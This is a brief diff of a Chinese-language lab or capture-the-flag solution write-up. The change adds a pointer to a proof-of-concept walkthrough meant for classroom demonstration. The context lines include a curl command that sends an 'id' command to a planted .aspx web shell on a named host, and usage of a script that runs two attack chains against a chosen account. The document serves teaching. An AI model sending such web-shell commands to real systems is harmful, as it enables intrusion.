@@ -241,6 +241,8 @@ curl -s "https://ccsys.nclu.yuan-tw.net/GA/Space/Documents/<shell>.aspx?c=id;hos
 
 ### 解題腳本
 
+逐步的指令與實際輸出見 [`poc-walkthrough.md`](poc-walkthrough.md)（Mac 終端機版本，適合課堂示範）。
+
 ```bash
 solutions/run.sh                    # 兩條鏈都跑，目標自動挑選
 solutions/run.sh --user wangsf      # 第一條鏈指定帳號
